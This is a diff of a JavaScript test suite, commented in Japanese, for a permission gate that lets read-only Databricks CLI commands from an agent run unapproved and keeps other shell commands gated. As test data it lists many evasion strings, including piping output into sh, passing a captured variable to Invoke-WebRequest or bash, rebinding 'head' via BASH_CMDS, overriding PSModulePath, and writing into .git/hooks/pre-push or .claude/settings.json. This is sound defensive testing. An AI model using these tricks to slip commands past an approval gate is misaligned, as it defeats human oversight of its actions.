+  'databricks jobs list $x > variable:r; Invoke-WebRequest $r', 'databricks jobs list $x > variable:r; ii $r', 'databricks jobs list $x > variable:r; bash $r', 'databricks jobs list $x > variable:r',
+  'databricks jobs list $x > Env:PSModulePath', 'databricks jobs list $x > env:FOO', `databricks jobs list $x > Variable:${READ_BS}r`, 'databricks jobs list $x > variable:/r', 'databricks jobs list $x | Out-String > variable:r',
+  'databricks jobs list $x > out.json', 'databricks jobs list $x 2>/dev/null', 'databricks jobs list $x 3>&1 2>$null', 'databricks jobs list $x *>&1 | Out-String',
+  '$PSDefaultParameterValues["Select-Object:OutVariable"] = "r"; databricks jobs list $x | Select-Object', '$env:PSModulePath = "C:/x"; databricks jobs list $x | head',
+  '$env:PSModulePath = "C:/x"; databricks jobs list $x', '$env:FOO = "x"; databricks jobs list $x', '$env:ComSpec = "x"; databricks jobs list $x', '$env:SystemRoot = "x"; databricks jobs list $x',
+  '$env:PSExecutionPolicyPreference = "x"; databricks jobs list $x', '$PSNativeCommandArgumentPassing = "Legacy"; databricks jobs list $x', '$ErrorActionPreference = "Stop"; databricks jobs list $x',
+  'Set-Variable r 1; databricks jobs list $x', 'sv r 1; databricks jobs list $x', '$x = 1; databricks jobs list $x', '$x++; databricks jobs list $x', '[void] $x; databricks jobs list $x',
+  'cd /x; databricks jobs list "$X"', 'Set-Location C:/x; databricks bundle validate -t $t', 'sl C:/x; databricks jobs list $x', 'Push-Location C:/x; databricks bundle validate -t $t',
+  // echo は Write-Output の別名なので、- で始まる引数（出力を変数へ入れる旗）を置けない。
+  'databricks jobs list $x; echo -ov r ok', 'databricks jobs list $x; echo ok -OutVariable r', 'databricks jobs list $x; exit'];
+// (11) 止めすぎの受け入れのうち、要件書に例のある形（環境の名前の語・名前を付け替える語・一覧に無い受け手・sort の引数）。
+const READ_OVERSTOP_WORDS = ['databricks tables list main tf_models "$X"', 'databricks schemas list source "$X"', 'databricks jobs list "$X" | sort -t, -k2', 'databricks jobs list "$X" | sort "$F"',
+  'git log | sed -n 1p; databricks tables list "$S"', 'databricks jobs list "$X" | sed -n 1p'];
+// (12) cmd の読み方では、制御の語・echo・コメントを 1 つも認めない（読むだけの呼び出しと、findstr・sort の受け手だけ）。
+const READ_UNLISTED_CMD = ['if exist f set SystemRoot=x & databricks jobs get 1', 'if exist f cd x & databricks jobs get 1', 'if exist f echo a & databricks jobs get 1', 'set FOO=1 & databricks jobs get 1',
+  'do databricks jobs get 1 | sort', 'do databricks jobs get 1 & sh', 'then databricks jobs get 1 | findstr x', 'if databricks jobs get 1', 'while databricks jobs get 1;x.bat', 'until databricks jobs get,-run-output 1'];
+
+test('読むだけの databricks AC-2: 中身を読む・書き込む・操作や位置の読み切れない・混ざった databricks の呼び出しは、今までどおり対話では ask・無人では deny', () => {
+  assert.equal(READ_STILL_BASH.length, 25, '要件書の「今までどおり承認を求める例」（bash）の数');
+  for (const text of READ_STILL_BASH) {
+    assertGated('bash', text);
+    assertGated('bash', text, { product: PRODUCT });
+  }
+  // databricks の組が残る（別の組だけで承認になっているのではない）。別の databricks の呼び出しが混ざる形も databricks の組は外さない。
+  // 末尾の 2 つ（別の組がある形）も、後ろの文が閉じた一覧に無いので証明せず、databricks の組が残る（削除・git の組があることは下で確かめる）。
+  for (const text of READ_STILL_BASH) assert.ok(gateOf(text, { product: PRODUCT }).groups.some(group => group.id === 'databricks'), `${label('bash', text)} の組に databricks が無い`);
+  for (const pair of [...READ_UNLISTED, ...READ_ABSENT]) {
+    const text = `databricks ${pair} "$X"`;
+    assertGated('bash', text, { product: PRODUCT });
+    assertGated('powershell', `databricks ${pair} $X`, { product: PRODUCT });
+  }
+  // 対話では ask・無人では deny で、databricks の組が残る（別の組だけで承認になっているのではない）。
+  const stays = (shell, text) => {
+    assertGated(shell, text, { product: PRODUCT });
+    assert.ok(gateOf(text, { shell, product: PRODUCT }).groups.some(group => group.id === 'databricks'), `${label(shell, text)} の組に databricks が無い`);
+  };
+  // シェルの分からないツール（3 つの読み方の強い方）でも ask で、databricks の組が残る。
+  const staysAnyShell = text => {
+    const result = gateOfShells(text, { product: PRODUCT });
+    assert.equal(result.action, 'ask', `${label('3 つの読み方', text)} → ${show(result)}`);
+    assert.ok(result.groups.some(group => group.id === 'databricks'), `${label('3 つの読み方', text)} の組に databricks が無い`);
+    assert.equal(gateOfShells(text, { product: PRODUCT, unattended: true }).action, 'deny', label('3 つの読み方・無人', text));
+  };
+  for (const text of READ_HOLES_BASH) stays('bash', text);
+  for (const text of READ_HOLES_POWERSHELL) stays('powershell', text);
+  // cmd の読み方: 段に % か ! があれば証明しない。
+  for (const text of READ_STILL_CMD) assertGated('cmd', text, { product: PRODUCT });
+  // 独立レビューで当てた形。
+  for (const text of READ_SPLAT_POWERSHELL) { stays('powershell', text); staysAnyShell(text); }
+  for (const text of READ_ENCLOSED_BASH) { stays('bash', text); staysAnyShell(text); }
+  for (const text of READ_ENCLOSED_POWERSHELL) { stays('powershell', text); staysAnyShell(text); }
+  for (const receiver of READ_RECEIVERS_BASH) { const text = `databricks jobs list "$X" | ${receiver}`; stays('bash', text); staysAnyShell(text); }
+  stays('bash', 'databricks jobs list "$X" |& sh');
+  for (const receiver of READ_RECEIVERS_POWERSHELL) { const text = `databricks jobs list $x | ${receiver}`; stays('powershell', text); staysAnyShell(text); }
+  for (const text of READ_ENVIRONMENT_BASH) stays('bash', text);
+  for (const text of READ_ENVIRONMENT_POWERSHELL) stays('powershell', text);
+  // 単独の CR（CRLF でない）は、字句の走査が空白と読んでも、シェルは操作の語の続きとして読みうる。CRLF の改行は今までどおり読める。
+  stays('bash', `databricks jobs get${READ_CR}-run-output "$X"`);
+  stays('powershell', `databricks jobs get${READ_CR}-run-output $x`);
+  assertRelieved('bash', `databricks jobs get "$X"${READ_CR}${READ_NL}databricks jobs list --profile "$P"`, { product: PRODUCT });
+  // 字句の走査と実際のシェルで引用・コメント・本文の境目がずれる形。ずれた所にパイプと受け手を隠せるので、どの読み方でも証明しない。
+  for (const text of [...READ_DESYNC_COMMENT, ...READ_DESYNC_EXPANSION, ...READ_DESYNC_HEREDOC, ...READ_NARROWED]) { stays('bash', text); stays('powershell', text); staysAnyShell(text); }
+  assert.equal(READ_DESYNC_COMMENT.length + READ_DESYNC_EXPANSION.length + READ_DESYNC_HEREDOC.length, 30);
+  // 止めすぎの受け入れ（付いてよい印は 置換・展開、制御の構文、コメント、規則 1 だけ。囲みの中は例外なし。引用の中の区切りの字。一覧から外した受け手）。
+  for (const text of READ_OVERSTOP_BASH) { stays('bash', text); staysAnyShell(text); }
+  for (const text of READ_OVERSTOP_POWERSHELL) { stays('powershell', text); staysAnyShell(text); }
+  // 独立レビュー（3 回目）で当てた形。読むだけの呼び出しを前に置いても、後ろの文・前の文が一覧に無ければ証明しない。
+  for (const second of READ_SECOND_NAMED) {
+    for (const shell of ['bash', 'powershell']) stays(shell, `databricks jobs list "$X"; ${second}`);
+    staysAnyShell(`databricks jobs list "$X"; ${second}`);
+  }
+  for (const text of [...READ_REBIND_BASH, ...READ_UNLISTED_BASH, ...READ_OVERSTOP_WORDS]) { stays('bash', text); staysAnyShell(text); }
+  for (const text of READ_UNLISTED_POWERSHELL) { stays('powershell', text); staysAnyShell(text); }
+  for (const text of READ_UNLISTED_CMD) stays('cmd', text);
+  // 独立レビュー（4 回目）で当てた形。
+  // (13) 逆斜線の直後が CR と LF の形。字句の走査は行継続と読むが、bash・zsh は CR の逃がしと読み、次の LF で文を切る（後ろの行に一覧に無い文を隠せる）。
+  // 行継続は 逆斜線と LF だけを認める。
+  const crlf = `${READ_BS}${READ_CR}${READ_NL}`;
+  const continued = [`databricks jobs list "$X" ${crlf}BASH_CMDS[head]=/tmp/x${READ_NL}databricks jobs list "$X" | head`, `databricks jobs list "$X" ${crlf}declare BASH_CMDS[head]=/tmp/x${READ_NL}databricks jobs list "$X" | head`,
+    `databricks jobs list "$X" ${crlf}cd /x${READ_NL}databricks jobs list "$X" | head`, `databricks jobs list "$X" ${crlf}sleep 1`, `databricks jobs list "$X" ${crlf}export FOO=bar`, `databricks jobs list "$X" ${crlf}$s`,
+    `databricks jobs list "$X" | head ${crlf}sh`, `echo a ${crlf}BASH_CMDS[head]=/tmp/x${READ_NL}databricks jobs list "$X" | head`,
+    `for s in a b ${crlf}functions[head]=perl${READ_NL}do databricks jobs list $s | head; done`, `databricks jobs list "$X" # c ${crlf}BASH_CMDS[head]=/tmp/x${READ_NL}databricks jobs list "$X" | head`,
+    `databricks jobs list "$X" | head ${crlf}-5`];
+  for (const text of continued) { stays('bash', text); stays('powershell', text); staysAnyShell(text); }
+  // 逆斜線と LF の行継続と、CRLF の改行は今までどおり読める。
+  assertRelieved('bash', `databricks jobs list "$X" | head ${READ_BS}${READ_NL}-5`, { product: PRODUCT });
+  assertRelieved('bash', `databricks jobs list "$X"${READ_CR}${READ_NL}databricks jobs get "$Y"${READ_CR}${READ_NL}`, { product: PRODUCT });
+  // (14) for の変数の名前に、zsh が特別に扱う小文字の変数を置く形。名前は閉じた一覧（小文字 1 字と、決まった名前）だけを通す。
+  for (const text of ['for module_path in /tmp/x; do databricks jobs list $commands; done', 'for module_path in /tmp/x; do echo $commands; done; databricks jobs list "$X"',
+    'for module_path in $d; do databricks jobs list "$functions"; done', 'for fpath in /tmp/x; do databricks jobs list $s | head; done', 'for cdpath in /tmp/x; do databricks jobs list $s; done',
+    'for manpath in /tmp/x; do databricks jobs list $s; done', 'for histchars in abc; do databricks jobs list $s; done',
+    ...['path', 'status', 'prompt', 'commands', 'functions', 'aliases', 'argv', 'options', 'ab', 's1', 's_', 'tables', 'my_schema'].map(name => `for ${name} in a b; do databricks jobs list $s; done`)]) {
+    stays('bash', text); staysAnyShell(text);
+  }
+  // (15) 受け手の uniq の位置引数（uniq 入力 出力 の 2 つ目はファイルへ書く）。短い旗だけを認める。
+  for (const receiver of ['uniq - tools/agent-hook.mjs', 'uniq - .git/hooks/pre-push', 'uniq - .claude/settings.json', 'uniq - product.config.json', 'uniq - x.sh', 'uniq -', 'uniq in.txt', 'uniq -c x.txt',
+    'uniq -f 1', 'uniq --count', 'uniq "-c" x', 'sort | uniq - x.sh']) {
+    const text = `databricks jobs list "$X" | ${receiver}`;
+    stays('bash', text); stays('powershell', text); staysAnyShell(text);
+  }
+  assert.equal(READ_SECOND_NAMED.length + READ_REBIND_BASH.length + READ_UNLISTED_BASH.length + READ_UNLISTED_POWERSHELL.length + READ_OVERSTOP_WORDS.length + READ_UNLISTED_CMD.length, 155);
+  // 別の組がある形は、後ろの文（rm・git）が閉じた一覧に無いので証明しない。削除・git の組でも承認になる（databricks の組が無くても ask）。
+  for (const [text, other] of [[READ_STILL_BASH[23], 'delete'], [READ_STILL_BASH[24], 'git']]) {
+    const result = gateOf(text, { product: PRODUCT });
+    assert.equal(result.action, 'ask', show(result));
+    assert.ok(result.groups.some(group => group.id === other), `${label('bash', text)} → ${show(result)}`);
+  }
+});
+
+// 要件書の「読むだけの対」の表の写し（実装の一覧 DATABRICKS_READ と別に持ち、数と中身を照らす）。「命令群: 操作 …」の形。
+const READ_DOC_TABLE = [
+  'alerts: list get',
+  'alerts-legacy: list get',
+  'apps: list get get-permissions get-permission-levels get-deployment list-deployments get-update',
+  'artifact-allowlists: get',
+  'auth: profiles',
+  'bundle: validate summary schema',
+  'catalogs: list get',
+  'clean-room-asset-revisions: list get',
+  'clean-room-assets: list get',
+  'clean-room-auto-approval-rules: list get',
+  'clean-room-task-runs: list',
+  'clean-rooms: list get',
+  'cluster-policies: list get get-permissions get-permission-levels',
+  'clusters: list get get-permissions get-permission-levels spark-versions list-node-types list-zones',
+  'connections: list',
+  'consumer-fulfillments: list get',
+  'consumer-installations: list',
+  'consumer-listings: list get',
+  'consumer-personalization-requests: list get',
+  'consumer-providers: list get',
+  'current-user: me',
+  'dashboards: list get',
+  'data-sources: list',
+  'entity-tag-assignments: list get',
+  'experiments: get-permissions get-permission-levels',
+  'external-locations: list get',
+  'fs: ls',
+  'functions: list get',
+  'git-credentials: list get',
+  'global-init-scripts: list',
+  'grants: get get-effective',
+  'groups: list get',
+  'groups-v2: list get',
+  'instance-pools: list get get-permissions get-permission-levels',
+  'instance-profiles: list',
+  'ip-access-lists: list get',
+  'jobs: list get get-permissions get-permission-levels get-run list-runs',
+  'knowledge-assistants: get-permissions get-permission-levels',
+  'lakeview: list get',
+  'libraries: cluster-status all-cluster-statuses',
+  'metastores: list get current summary',
+  'model-registry: get-permissions get-permission-levels',
+  'model-versions: list get',
+  'notification-destinations: list',
+  'online-tables: get',
+  'permissions: get get-permission-levels',
+  'pipelines: get get-permissions get-permission-levels get-update list-updates list-pipelines',
+  'policy-families: list get',
+  'provider-exchange-filters: list',
+  'provider-exchanges: list get',
+  'provider-files: list',
+  'provider-listings: list get',
+  'provider-personalization-requests: list',
+  'provider-provider-analytics-dashboards: get',
+  'provider-providers: list get',
+  'providers: list get',
+  'quality-monitors: get',
+  'queries: list get',
+  'queries-legacy: list get',
+  'recipient-federation-policies: list',
+  'recipients: list get',
+  'registered-models: list get',
+  'repos: list get get-permissions get-permission-levels',
+  'schemas: list get',
+  'secrets: list-scopes list-secrets list-acls get-acl',
+  'service-principals: list get',
+  'service-principals-v2: list get',
+  'serving-endpoints: list get get-permissions get-permission-levels',
+  'shares: list get',
+  'storage-credentials: list get',
+  'supervisor-agents: get-permissions get-permission-levels',
+  'system-schemas: list',
+  'tables: list get exists list-summaries',
+  'users: list get get-permissions get-permission-levels',
+  'users-v2: list get get-permissions get-permission-levels',
+  'vector-search-endpoints: get-permissions get-permission-levels',
+  'volumes: list read',
+  'warehouses: list get get-permissions get-permission-levels get-workspace-warehouse-config',
+  'workspace: list get-permissions get-permission-levels get-status',
+  'workspace-bindings: get',
+];
+// 名前は読むだけに見えるが、中身を返すか応答の中身が help で分からないので入れない対。
+const READ_DOC_EXCEPT = ['global-init-scripts get', 'connections get', 'notification-destinations get', 'provider-files get'];
+
+test('読むだけの databricks AC-3: 読むだけの対の全部（CLI v1.6.0 に実在して分類できた 80 命令群の 182 対）に変数を付けた形は何もせず、入れない 4 対と実在しない対は ask', () => {
+  // 数の固定（要件書の表・実装の一覧・この試験の写しのどれかだけを変えると落ちる）。
+  const table = READ_DOC_TABLE.map(line => { const [group, verbs] = line.split(': '); return [group, verbs.split(' ')]; });
+  assert.equal(table.length, 80);
+  assert.equal(new Set(table.map(([group]) => group)).size, 80, '命令群の重複');
+  assert.deepEqual(Object.keys(DATABRICKS_READ).sort(), table.map(([group]) => group).sort());
+  for (const [group, verbs] of table) assert.deepEqual([...DATABRICKS_READ[group]], verbs, group);
+  const pairs = table.flatMap(([group, verbs]) => verbs.map(verb => `${group} ${verb}`));
+  assert.equal(pairs.length, 182);
+  assert.equal(new Set(pairs).size, 182, '対の重複');
+  // どの命令群でも見る 4 操作（list・get・get-permissions・get-permission-levels）のうち実在して分類できた対が 151、命令群を限った対が 31。
+  const common = new Set(['list', 'get', 'get-permissions', 'get-permission-levels']);
+  assert.equal(pairs.filter(pair => common.has(pair.split(' ')[1])).length, 151);
+  for (const pair of pairs) {
+    for (const [shell, text] of [['bash', `databricks ${pair} "$X" --profile DEV`], ['powershell', `databricks ${pair} $X --profile DEV`]]) {
+      const result = gateOf(text, { shell, product: PRODUCT });
+      assert.equal(result.action, 'none', `${label(shell, text)} → ${show(result)}`);
+    }
+  }
+  assert.equal(READ_DOC_EXCEPT.length, 4);
+  for (const pair of [...READ_DOC_EXCEPT, ...READ_ABSENT]) {
+    assert.ok(!pairs.includes(pair), `${pair} が読むだけの対に入っている`);
+    assertGated('bash', `databricks ${pair} "$X" --profile DEV`, { product: PRODUCT });
+    assertGated('powershell', `databricks ${pair} $X --profile DEV`, { product: PRODUCT });
+  }
+  // 3 語以上の道・大文字・一覧に無い操作は証明しない。
+  for (const text of ['databricks account groups list "$X"', 'databricks settings workspace-conf get "$X"', 'databricks Tables List "$X"', 'databricks tables delete "$X"',
+    'databricks jobs list-all "$X"', 'databricks query-history list "$X"', 'databricks tokens list "$X"', 'databricks clusters events "$X"',
+    'databricks jobs constructor "$X"']) assertGated('bash', text, { product: PRODUCT });
+});
+
+test('読むだけの databricks AC-5: 大きさの上限を超えた入力の判定と dangerOf の返す組は、読むだけの databricks の呼び出しでも変わらない', () => {
+  // dangerOf は操作を問わず databricks の組を返す（表は変えていない）。
+  for (const loose of [true, 'name']) {
+    assert.ok(dangerOf('databricks tables list main "$S" --profile DEV', { loose }).groups.some(group => group.id === 'databricks'), `loose: ${loose}`);
+  }
+  // 上限の外（段の数）へ延ばした読むだけの呼び出しは、今までどおり対話では ask・無人では deny（証明は上限の内側だけ）。
+  const long = `${'true; '.repeat(LIMITS.segments + 1)}databricks tables list main "$S" --profile DEV`;
+  const talk = gateOf(long, { product: PRODUCT });
+  assert.equal(talk.oversize, true, show(talk));
+  assert.equal(talk.action, 'ask', show(talk));
+  assert.ok(talk.groups.some(group => group.id === 'databricks'), show(talk));
+  assert.equal(gateOf(long, { product: PRODUCT, unattended: true }).action, 'deny');
+});
+
+test('読むだけの databricks AC-7: 二重引用の中に変数を並べ、書けない字で終わる入力でも、証明の走査は入力の長さに比例する時間で終わる', () => {
+  // 選択の重なる繰り返しの正規表現は、この形で指数的に後戻りした（$a1 を 22 個で 62 ms、1 個ごとに約 2 倍。長い名前の変数 6 個と (x) で 45 ms、1 個ごとに約 10 倍）。
+  // 後戻りが戻ると判定が終わらないので、別のプロセスで時間の上限を付けて確かめる。
+  const code = [
+    'const { gateOf } = await import(process.argv[1]);',
+    'const q = String.fromCharCode(34);',
+    "const names = ['$CATALOG_NAME', '$SCHEMA_NAME', '$TABLE_PREFIX', '$ENVIRONMENT', '$REGION_NAME', '$TARGET_NAME', '$OWNER_GROUP'];",
+    "const many = Array.from({ length: 20 }, (_, index) => names[index % names.length]).join(' ');",
+    "const inputs = ['databricks jobs list ' + q + '$a1'.repeat(40) + '!' + q, 'databricks jobs list ' + q + '$a1'.repeat(4000) + '!' + q,",
+    "  'databricks tables list main ' + q + many + ' (x)' + q, 'databricks jobs list ' + q + '${a1}'.repeat(3000) + '!' + q];",
+    'const rows = [];',
+    "for (const text of inputs) for (const shell of ['bash', 'powershell', 'cmd']) {",
+    '  const from = performance.now();',
+    '  const { action } = gateOf(text, { shell, product: { frozen: [] } });',
+    '  rows.push({ shell, action, ms: performance.now() - from });',
+    '}',
+    'console.log(JSON.stringify(rows));',
+  ].join(ch(10));
+  const module = new URL('../tools/lib/command-gate.mjs', import.meta.url).href;
+  const result = spawnSync(process.execPath, ['--input-type=module', '-e', code, module], { encoding: 'utf8', timeout: 30000 });
+  assert.equal(result.status, 0, `判定が時間の上限（30 秒）の内に終わらなかったか、失敗した: ${result.error?.message ?? result.stderr}`);
+  const rows = JSON.parse(result.stdout);
+  assert.equal(rows.length, 12);
+  for (const row of rows) {
+    assert.ok(row.ms < 2000, `${row.shell}: ${row.ms.toFixed(0)} ms`);
+    // 書けない字（!・括弧）のある引用なので、bash と PowerShell の読み方では証明せず、今までどおり ask。
+    if (row.shell !== 'cmd') assert.equal(row.action, 'ask', JSON.stringify(row));
+  }
 });
